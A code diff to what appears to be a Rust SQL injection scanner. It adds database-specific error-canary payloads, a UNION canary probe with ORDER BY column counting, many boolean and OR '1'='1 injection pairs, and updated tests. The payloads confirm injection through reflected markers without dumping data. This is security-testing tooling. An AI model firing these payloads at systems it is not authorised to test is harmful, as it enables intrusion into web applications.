@@ -115,10 +115,12 @@ impl<'a> Scanner<'a> {
         // 1) Syntax-break / error differential (weak signal alone), and
         // context inference for the adaptive oracle.
         let mut quote_error = false;
+        let mut dbms_hint: Option<&'static str> = None;
         let mut error_signal: Option<(i32, String)> = None;
         for probe in [format!("{value}'"), format!("{value}\"")] {
             let (r, fp) = self.fetch_value(param, &probe)?;
             if let Some(sig) = sql_error(&r.body) {
+                dbms_hint = dbms_from_error(&r.body);
                 let dbms = dbms_from_error(&r.body)
                     .map(|d| format!(", DBMS fingerprint: {d}"))
                     .unwrap_or_default();
@@ -161,7 +163,8 @@ impl<'a> Scanner<'a> {
 
         // 2) Adaptive oracle: probe the inferred context first, stop at
         // the first reproducible confirmation, skip the other contexts.
-        let candidates = oracle_candidates(context, &value, quote_error, self.cfg.deep);
+        let candidates =
+            oracle_candidates(context, &value, &param.leaf, quote_error, self.cfg.deep);
         let mut confirmed_label: Option<&str> = None;
         let mut skipped: Vec<&str> = Vec::new();
         for (label, t, f, points) in &candidates {
@@ -202,6 +205,22 @@ impl<'a> Scanner<'a> {
                 format!(", skipped {}", skipped.join(", "))
             },
         ));
+
+        // 2b) Deep error-canary / UNION canary proof families.
+        if self.cfg.deep && finding.score < 70 {
+            if quote_error {
+                if let Some(ev) = self.error_canary_probe(param, &value, dbms_hint)? {
+                    finding.score += 70;
+                    finding.evidence.push(ev);
+                }
+            }
+            if finding.score < 70 {
+                if let Some(ev) = self.union_canary_probe(param, &value)? {
+                    finding.score += 70;
+                    finding.evidence.push(ev);
+                }
+            }
+        }
 
         // 3) Type confusion, only while the verdict is still open.
         if finding.score < 70 {
@@ -327,6 +346,125 @@ impl<'a> Scanner<'a> {
         self.surface_header = None;
         Ok(finding)
     }
+
+    fn canary_marker(&self) -> String {
+        format!(
+            "sh{:x}{:x}",
+            self.requests,
+            std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .map(|d| d.as_millis() % 0xffffff)
+                .unwrap_or(0)
+        )
+    }
+
+    /// Error-canary: our marker reflected inside a DBMS error,
+    /// twice, with a benign same-keyword control staying clean.
+    pub(crate) fn error_canary_probe(
+        &mut self,
+        param: &TargetParam,
+        value: &str,
+        hint: Option<&'static str>,
+    ) -> Result<Option<String>, String> {
+        let marker = self.canary_marker();
+        let mut families: Vec<(&str, String, String, &str)> = vec![
+            (
+                "error/canary-postgres",
+                format!("{value}' AND 1=CAST('{marker}' AS int)-- -"),
+                format!("{value}' AND 1=CAST('1' AS int)-- -"),
+                "invalid input syntax",
+            ),
+            (
+                "error/canary-mysql",
+                format!("{value}' AND extractvalue(1,concat(0x7e,'{marker}')) IS NULL-- -"),
+                format!("{value}' AND extractvalue(1,'/a')=''-- -"),
+                "xpath syntax error",
+            ),
+            (
+                "error/canary-mssql",
+                format!("{value}' AND 1=CONVERT(int,'{marker}')-- -"),
+                format!("{value}' AND 1=CONVERT(int,'1')-- -"),
+                "conversion failed",
+            ),
+            (
+                "error/canary-oracle",
+                format!("{value}' AND (SELECT UPPER(XMLType(CHR(60)||CHR(58)||'{marker}'||CHR(62))) FROM dual) IS NOT NULL-- -"),
+                format!("{value}' AND (SELECT UPPER(XMLType('<a/>')) FROM dual) IS NOT NULL-- -"),
+                "ora-",
+            ),
+        ];
+        if let Some(h) = hint {
+            let key = h.to_ascii_lowercase();
+            let key = key.split('/').next().unwrap_or("").to_string();
+            families.sort_by_key(|f| if f.0.contains(&key) { 0 } else { 1 });
+        }
+        for (label, probe, control, prefix) in families {
+            let (r1, _) = self.fetch_value(param, &probe)?;
+            let body1 = r1.body.to_ascii_lowercase();
+            if !body1.contains(&marker) || !body1.contains(prefix) {
+                continue;
+            }
+            let (rc, _) = self.fetch_value(param, &control)?;
+            if rc.body.to_ascii_lowercase().contains(&marker) {
+                continue;
+            }
+            let (r2, _) = self.fetch_value(param, &probe)?;
+            let body2 = r2.body.to_ascii_lowercase();
+            if body2.contains(&marker) && body2.contains(prefix) {
+                return Ok(Some(format!(
+                    "{label}: marker reflected in DBMS error twice, benign control clean"
+                )));
+            }
+        }
+        Ok(None)
+    }
+
+    /// UNION canary: fabricated row with our marker, zero data dump.
+    pub(crate) fn union_canary_probe(
+        &mut self,
+        param: &TargetParam,
+        value: &str,
+    ) -> Result<Option<String>, String> {
+        let mut columns: Option<usize> = None;
+        for n in 1..=12usize {
+            let probe = format!("{value}' ORDER BY {n}-- -");
+            let (r, _) = self.fetch_value(param, &probe)?;
+            if r.status >= 500 || sql_error(&r.body).is_some() {
+                if n > 1 {
+                    columns = Some(n - 1);
+                }
+                break;
+            }
+        }
+        let Some(cols) = columns else {
+            return Ok(None);
+        };
+        let marker = self.canary_marker();
+        for pos in 0..cols {
+            let select: Vec<String> = (0..cols)
+                .map(|i| {
+                    if i == pos {
+                        format!("'{marker}'")
+                    } else {
+                        "NULL".to_string()
+                    }
+                })
+                .collect();
+            let probe = format!("{value}' AND 1=2 UNION ALL SELECT {}-- -", select.join(","));
+            let (r1, _) = self.fetch_value(param, &probe)?;
+            if !r1.body.contains(&marker) {
+                continue;
+            }
+            let (r2, _) = self.fetch_value(param, &probe)?;
+            if r2.body.contains(&marker) {
+                return Ok(Some(format!(
+                    "union/canary: marker reflected twice, {cols} columns, position {}",
+                    pos + 1
+                )));
+            }
+        }
+        Ok(None)
+    }
 }
 
 /// Timing payload families per DBMS, tried in order until one
@@ -379,6 +517,7 @@ pub(crate) fn timing_families(
 pub(crate) fn oracle_candidates(
     context: SqlContext,
     value: &str,
+    param_name: &str,
     quote_error: bool,
     deep: bool,
 ) -> Vec<(&'static str, String, String, i32)> {
@@ -403,26 +542,26 @@ pub(crate) fn oracle_candidates(
     let closing_pairs = [
         (
             "boolean/like-paren",
-            format!("{value}%')) AND 1=1-- "),
-            format!("{value}%')) AND 1=2-- "),
+            format!("{value}%')) AND 1=1-- -"),
+            format!("{value}%')) AND 1=2-- -"),
             70,
         ),
         (
             "boolean/like",
-            format!("{value}%' AND 1=1-- "),
-            format!("{value}%' AND 1=2-- "),
+            format!("{value}%' AND 1=1-- -"),
+            format!("{value}%' AND 1=2-- -"),
             70,
         ),
         (
             "boolean/paren",
-            format!("{value}') AND 1=1-- "),
-            format!("{value}') AND 1=2-- "),
+            format!("{value}') AND 1=1-- -"),
+            format!("{value}') AND 1=2-- -"),
             70,
         ),
         (
             "boolean/comment",
-            format!("{value}' AND 1=1-- "),
-            format!("{value}' AND 1=2-- "),
+            format!("{value}' AND 1=1-- -"),
+            format!("{value}' AND 1=2-- -"),
             70,
         ),
     ];
@@ -444,14 +583,14 @@ pub(crate) fn oracle_candidates(
         ),
         (
             "boolean/double-quote-paren",
-            format!("{value}\") AND 1=1-- "),
-            format!("{value}\") AND 1=2-- "),
+            format!("{value}\") AND 1=1-- -"),
+            format!("{value}\") AND 1=2-- -"),
             70,
         ),
         (
             "boolean/conditional-error",
-            format!("{value}' AND (SELECT CASE WHEN 1=1 THEN 1 ELSE 1/0 END)=1-- "),
-            format!("{value}' AND (SELECT CASE WHEN 1=2 THEN 1 ELSE 1/0 END)=1-- "),
+            format!("{value}' AND (SELECT CASE WHEN 1=1 THEN 1 ELSE 1/0 END)=1-- -"),
+            format!("{value}' AND (SELECT CASE WHEN 1=2 THEN 1 ELSE 1/0 END)=1-- -"),
             70,
         ),
         (
@@ -470,42 +609,148 @@ pub(crate) fn oracle_candidates(
         ),
         (
             "boolean/numeric-paren",
-            format!("{value}) AND 1=1-- "),
-            format!("{value}) AND 1=2-- "),
+            format!("{value}) AND 1=1-- -"),
+            format!("{value}) AND 1=2-- -"),
             70,
         ),
         (
             "boolean/numeric-comment",
-            format!("{value} AND 1=1-- "),
-            format!("{value} AND 1=2-- "),
+            format!("{value} AND 1=1-- -"),
+            format!("{value} AND 1=2-- -"),
             70,
         ),
         (
             "boolean/numeric-conditional-error",
-            format!("{value} AND (SELECT CASE WHEN 1=1 THEN 1 ELSE 1/0 END)=1-- "),
-            format!("{value} AND (SELECT CASE WHEN 1=2 THEN 1 ELSE 1/0 END)=1-- "),
+            format!("{value} AND (SELECT CASE WHEN 1=1 THEN 1 ELSE 1/0 END)=1-- -"),
+            format!("{value} AND (SELECT CASE WHEN 1=2 THEN 1 ELSE 1/0 END)=1-- -"),
             70,
         ),
     ];
+    // Rebalanced closings (no comment): survive filtered `--`,
+    // trimmed trailing space, and trailing query structure.
+    let rebalanced_pairs = [
+        (
+            "boolean/paren-rebalanced",
+            format!("{value}') AND ('1'='1"),
+            format!("{value}') AND ('1'='2"),
+            70,
+        ),
+        (
+            "boolean/like-rebalanced",
+            format!("{value}%' AND '1%'='1"),
+            format!("{value}%' AND '1%'='2"),
+            70,
+        ),
+        (
+            "boolean/paren2-rebalanced",
+            format!("{value}')) AND (('1'='1"),
+            format!("{value}')) AND (('1'='2"),
+            70,
+        ),
+    ];
+    let numeric_rebalanced = (
+        "boolean/numeric-paren-rebalanced",
+        format!("{value}) AND (1=1"),
+        format!("{value}) AND (1=2"),
+        70,
+    );
+    let or_pair = (
+        "boolean/or",
+        format!("{value}' OR '1'='1"),
+        format!("{value}' OR '1'='2"),
+        70,
+    );
+    let numeric_or_pair = (
+        "boolean/numeric-or",
+        format!("{value} OR 1=1"),
+        format!("{value} OR 1=2"),
+        70,
+    );
+    // Identifier direction: no assumed column name.
+    let direction_pairs = [
+        (
+            "identifier/direction",
+            format!("{value} ASC-- -"),
+            format!("{value} DESC-- -"),
+            70,
+        ),
+        (
+            "identifier/backtick-direction",
+            format!("{value}` ASC-- -"),
+            format!("{value}` DESC-- -"),
+            70,
+        ),
+        (
+            "identifier/bracket-direction",
+            format!("{value}] ASC-- -"),
+            format!("{value}] DESC-- -"),
+            70,
+        ),
+        (
+            "identifier/dq-direction",
+            format!("{value}\" ASC-- -"),
+            format!("{value}\" DESC-- -"),
+            70,
+        ),
+    ];
+    let limit_pair = (
+        "boolean/limit-case",
+        format!("(CASE WHEN 1=1 THEN {value} ELSE 1 END)"),
+        format!("(CASE WHEN 1=2 THEN {value} ELSE 1 END)"),
+        70,
+    );
+    let is_limit_param = ["limit", "per_page", "page_size", "top", "offset"]
+        .contains(&param_name.to_ascii_lowercase().as_str())
+        && value.parse::<i64>().map(|n| n >= 2).unwrap_or(false);
     match context {
         SqlContext::Str => {
             let mut v = vec![string_pair, numeric_pair];
             if quote_error {
+                v.extend(rebalanced_pairs);
                 v.extend(closing_pairs);
+                // OR promotion: non-matching baselines give AND pairs
+                // no signal; quote_error proves SQL parsing.
+                v.push(or_pair);
+            } else {
+                // Suppressed-error apps: one probable closing pair.
+                v.push(rebalanced_pairs[0].clone());
             }
+            if deep {
+                v.extend(
+                    deep_string_pairs
+                        .into_iter()
+                        .filter(|c| c.0 != "boolean/or" || !quote_error),
+                );
+            }
+            v
+        }
+        SqlContext::Numeric => {
+            let mut v = vec![numeric_pair, string_pair, numeric_rebalanced];
+            if quote_error {
+                v.push(numeric_or_pair);
+            }
+            if is_limit_param {
+                v.push(limit_pair);
+            }
+            if deep {
+                v.extend(
+                    deep_numeric_pairs
+                        .into_iter()
+                        .filter(|c| c.0 != "boolean/numeric-or" || !quote_error),
+                );
+            }
+            v
+        }
+        SqlContext::Identifier => {
+            let mut v: Vec<_> = direction_pairs.into_iter().collect();
+            v.push(order_pair);
+            v.push(string_pair);
+            v.push(numeric_pair);
             if deep {
                 v.extend(deep_string_pairs);
             }
             v
         }
-        SqlContext::Numeric => {
-            let mut v = vec![numeric_pair, string_pair];
-            if deep {
-                v.extend(deep_numeric_pairs);
-            }
-            v
-        }
-        SqlContext::Identifier => vec![order_pair, string_pair, numeric_pair],
     }
 }
 
@@ -515,33 +760,44 @@ mod tests {
 
     #[test]
     fn closing_pairs_only_after_quote_error() {
-        let plain: Vec<_> = oracle_candidates(SqlContext::Str, "apple", false, false)
+        let plain: Vec<_> = oracle_candidates(SqlContext::Str, "apple", "q", false, false)
             .iter()
             .map(|c| c.0)
             .collect();
-        assert_eq!(plain, ["boolean/string", "boolean/numeric"]);
+        assert_eq!(
+            plain,
+            [
+                "boolean/string",
+                "boolean/numeric",
+                "boolean/paren-rebalanced"
+            ]
+        );
 
-        let closing = oracle_candidates(SqlContext::Str, "apple", true, false);
+        let closing = oracle_candidates(SqlContext::Str, "apple", "q", true, false);
         let labels: Vec<_> = closing.iter().map(|c| c.0).collect();
         assert_eq!(
             labels,
             [
                 "boolean/string",
                 "boolean/numeric",
+                "boolean/paren-rebalanced",
+                "boolean/like-rebalanced",
+                "boolean/paren2-rebalanced",
                 "boolean/like-paren",
                 "boolean/like",
                 "boolean/paren",
                 "boolean/comment",
+                "boolean/or",
             ]
         );
         // Juice Shop search shape: LIKE '%q%' inside double parentheses.
-        assert_eq!(closing[2].1, "apple%')) AND 1=1-- ");
-        assert_eq!(closing[2].2, "apple%')) AND 1=2-- ");
+        assert_eq!(closing[5].1, "apple%')) AND 1=1-- -");
+        assert_eq!(closing[5].2, "apple%')) AND 1=2-- -");
     }
 
     #[test]
     fn deep_pairs_only_with_deep_flag() {
-        let labels: Vec<_> = oracle_candidates(SqlContext::Str, "apple", false, true)
+        let labels: Vec<_> = oracle_candidates(SqlContext::Str, "apple", "q", false, true)
             .iter()
             .map(|c| c.0)
             .collect();
@@ -550,6 +806,7 @@ mod tests {
             [
                 "boolean/string",
                 "boolean/numeric",
+                "boolean/paren-rebalanced",
                 "boolean/or",
                 "boolean/double-quote",
                 "boolean/double-quote-paren",
@@ -557,7 +814,7 @@ mod tests {
                 "boolean/waf-comment",
             ]
         );
-        let numeric: Vec<_> = oracle_candidates(SqlContext::Numeric, "1", false, true)
+        let numeric: Vec<_> = oracle_candidates(SqlContext::Numeric, "1", "id", false, true)
             .iter()
             .map(|c| c.0)
             .collect();
